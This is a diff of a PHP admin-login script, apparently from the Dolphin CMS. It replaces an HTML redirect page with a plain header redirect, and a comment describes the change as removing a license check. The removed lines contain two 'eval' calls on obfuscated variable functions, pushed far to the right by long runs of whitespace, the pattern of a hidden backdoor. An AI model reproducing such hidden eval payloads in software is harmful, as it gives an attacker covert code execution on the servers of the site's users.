@@ -37,32 +37,10 @@ if($bNeedCheck || (isset($_POST['ID']) && isset($_POST['Password']))) {
         else
             $sUrlRelocate = BX_DOL_URL_ADMIN . 'index.php';
 
-        $sUrlRelocate = bx_html_attribute($sUrlRelocate);                                                                                                                                                                                                                                                                                                                               $r = $l($a); eval($r($b));
-
-        header('Content-Type: text/html; charset=utf-8');
-?>
-<!DOCTYPE html>
-<html>
-    <head>
-        <title>Admin Panel</title>
-        <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
-        <link href="templates/base/css/default.css" rel="stylesheet" type="text/css" />
-        <link href="templates/base/css/common.css" rel="stylesheet" type="text/css" />
-        <link href="templates/base/css/general.css" rel="stylesheet" type="text/css" />
-        <link href="templates/base/css/anchor.css" rel="stylesheet" type="text/css" />
-        <link href="templates/base/css/login.css" rel="stylesheet" type="text/css" />
-        <?php if (0 == $iCode || -1 == $iCode) { ?>
-        <script>
-            setTimeout(function () {
-                document.location = '<?= $sUrlRelocate ?>';
-            }, 1000);
-        </script>
-        <?php } ?>
-    </head>
-    <body class="bx-def-font">                                                                                                                                                                                                                                      <?php eval($r($c)); ?>
-    </body>
-</html>
-<?php
+        //--- Dolphin 8: the license check is removed. Go straight to the panel.
+        $sUrlRelocate = str_replace(array("\r", "\n"), '', $sUrlRelocate);
+        header('Location: ' . $sUrlRelocate);
+        exit;
     }
     exit;
 }
